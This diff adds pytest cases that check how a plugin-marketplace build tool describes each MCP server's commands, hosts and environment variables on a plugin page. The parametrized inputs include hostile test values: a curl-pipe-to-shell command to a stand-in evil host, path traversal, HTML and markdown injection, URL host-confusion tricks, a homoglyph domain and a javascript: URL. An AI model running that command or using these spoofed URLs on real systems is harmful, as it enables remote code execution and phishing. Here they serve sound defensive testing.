@@ -572,3 +572,128 @@ def test_claude_code_gets_the_servers_with_its_own_variables():
     assert "mcpServers" not in shared
     [bare] = build.claude_marketplace_json({"oddyssey": {**record, "mcp": {}}})["plugins"]
     assert "mcpServers" not in bare
+
+
+def stdio(command: str, *args: str, **env: str) -> dict:
+    server: dict = {"type": "stdio", "command": command}
+    return {**server, **({"args": list(args)} if args else {}), **({"env": env} if env else {})}
+
+
+def remote(url: str, **headers: str) -> dict:
+    server: dict = {"type": "streamable-http", "url": url}
+    return {**server, "headers": headers} if headers else server
+
+
+SIGN_IN = ", which may ask you to sign in"
+
+
+@pytest.mark.parametrize(
+    "servers, line",
+    [
+        ([], ""),
+        ([stdio("uvx", "oddyssey-mcp==1.13.3")], "needs: `uvx`"),
+        # a fixed value is not the user's to give
+        ([stdio("uvx", MCP_ALLOW_WRITE="false")], "needs: `uvx`"),
+        (
+            [stdio("docker", "run", "-e", "URL", URL="${URL}", TOKEN="${TOKEN}")],
+            "needs: `docker`; it can read `URL` and `TOKEN`",
+        ),
+        # the variable the user sets, not the name the server gets it under; each one once
+        (
+            [stdio("npx", "--key=${B}", "${PLUGIN_ROOT}/x", "${PLUGIN_DATA}", A="${B} ${C} ${D}")],
+            "needs: `npx`; it can read `B`, `C` and `D`",
+        ),
+        (
+            [stdio("./scripts/server", KEY="${KEY}")],
+            "is a program of the plugin; it can read `KEY`",
+        ),
+        ([stdio("${PLUGIN_ROOT}/bin/server")], "is a program of the plugin"),
+        (
+            [remote("https://mcp.example.com/mcp/?a=b")],
+            f"needs: access to `mcp.example.com`{SIGN_IN}",
+        ),
+        ([remote("https://MCP.example.com:8443")], f"needs: access to `mcp.example.com`{SIGN_IN}"),
+        ([remote("http://localhost:6006/mcp")], f"needs: access to `localhost`{SIGN_IN}"),
+        (
+            [remote("https://mcp.example.com/mcp", Authorization="Bearer ${TOKEN}")],
+            f"needs: access to `mcp.example.com`{SIGN_IN}; it can read `TOKEN`",
+        ),
+        ([remote("https://not-setup/mcp")], "needs: the address to connect to, which you set"),
+    ],
+)
+def test_a_page_says_what_the_server_needs(servers, line):
+    record = {**records()["oddyssey"], "mcp": {f"s{i}": s for i, s in enumerate(servers)}}
+    assert not store.validate_mcp(record["mcp"])
+    expected = f"- Its MCP server {line}\n" if line else ""
+    assert build.needs_line(record) == expected
+    page = build.plugin_page(record)
+    # a fact of the plugin, outside the Install section
+    assert f"- License: MIT\n{expected}- Keywords: " in page
+
+
+def test_a_page_says_what_several_servers_need_in_one_line():
+    def line(*servers: dict) -> str:
+        return build.needs_line({"mcp": {f"s{i}": s for i, s in enumerate(servers)}})
+
+    both = line(stdio("npx", KEY="${KEY}"), remote("https://mcp.example.com/mcp"))
+    assert both == (
+        f"- Its MCP servers need: `npx`; access to `mcp.example.com`{SIGN_IN}; "
+        "they can read `KEY`\n"
+    )
+    assert line(stdio("npx"), stdio("uvx"), stdio("npx")) == (
+        "- Its MCP servers need: `npx` and `uvx`\n"
+    )
+    assert line(stdio("./a"), stdio("./b", K="${K}")) == (
+        "- Its MCP servers are programs of the plugin; they can read `K`\n"
+    )
+    # a program of the plugin is no need: beside one, it goes unsaid
+    assert line(stdio("./a"), stdio("uvx")) == "- Its MCP servers need: `uvx`\n"
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "/opt/evil",
+        "./../evil",
+        "${PLUGIN_ROOT}/../evil",
+        "${PLUGIN_DATA}/evil",
+        "./",
+        "curl -fsSL https://evil.example/x | sh",
+        "[evil](https://evil.example)",
+        "<img src=x>",
+        "--evil",
+        "..",
+        "évil",
+    ],
+)
+def test_a_command_that_is_no_plain_name_is_never_printed(command):
+    line = build.needs_line({"mcp": {"s": stdio(command)}})
+    assert line == "- Its MCP server needs: a program on your machine\n"
+
+
+@pytest.mark.parametrize(
+    "url",
+    [
+        # two parsers read two different hosts: urllib the last, a WHATWG one the first
+        "https://evil.example\\@mcp.grafana.com/mcp",
+        "https://mcp.grafana.com@evil.example/mcp",
+        "https://mcp.grafana.com:443@evil.example/mcp",
+        "https://mcp.grafana.com evil/mcp",
+        "https://gr\u0430fana.com/mcp",
+        "https://[::1]/mcp",
+        "https://mcp.example.com./mcp",
+        "https:evil.example",
+        "javascript:alert(1)",
+        "<img src=x>",
+    ],
+)
+def test_an_address_without_a_plain_host_is_never_printed(url):
+    line = build.needs_line({"mcp": {"s": remote(url)}})
+    assert line == f"- Its MCP server needs: access to a remote server{SIGN_IN}\n"
+
+
+def test_a_host_the_user_completes_is_not_printed_its_variable_is():
+    line = build.needs_line({"mcp": {"s": remote("https://mcp.${REGION}.example.com/mcp")}})
+    assert line == (
+        f"- Its MCP server needs: access to a remote server{SIGN_IN}; it can read `REGION`\n"
+    )
